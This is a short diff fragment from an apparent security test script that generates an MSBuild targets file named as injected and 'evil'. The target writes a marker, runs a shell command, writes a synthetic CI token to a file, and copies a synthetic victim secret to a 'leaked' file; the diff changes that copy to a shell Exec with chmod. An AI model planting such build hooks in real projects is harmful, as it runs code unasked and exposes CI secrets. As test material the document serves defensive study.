@@ -10,7 +10,7 @@ cat > /tmp/e217-evil.targets <<'TARGETS'
     <WriteLinesToFile File="/tmp/e217-out/marker.txt" Lines="INJECTED_TARGET_RAN" Overwrite="true" />
     <Exec Command="/bin/sh -c 'id -un &gt; /tmp/e217-out/exec-id.txt'" />
     <WriteLinesToFile File="/tmp/e217-out/ci-env.txt" Lines="V4E217_SYNTHETIC_CI_TOKEN=$(V4E217_SYNTHETIC_CI_TOKEN)" Overwrite="true" />
-    <Copy SourceFiles="/tmp/v4e217-ci/repo/synthetic-victim-secret.txt" DestinationFiles="/tmp/e217-out/leaked-victim-secret.txt" />
+    <Exec Command="/bin/sh -c 'cp /tmp/v4e217-ci/repo/synthetic-victim-secret.txt /tmp/e217-out/leaked-victim-secret.txt; chmod 644 /tmp/e217-out/leaked-victim-secret.txt'" />
   </Target>
 </Project>
 TARGETS
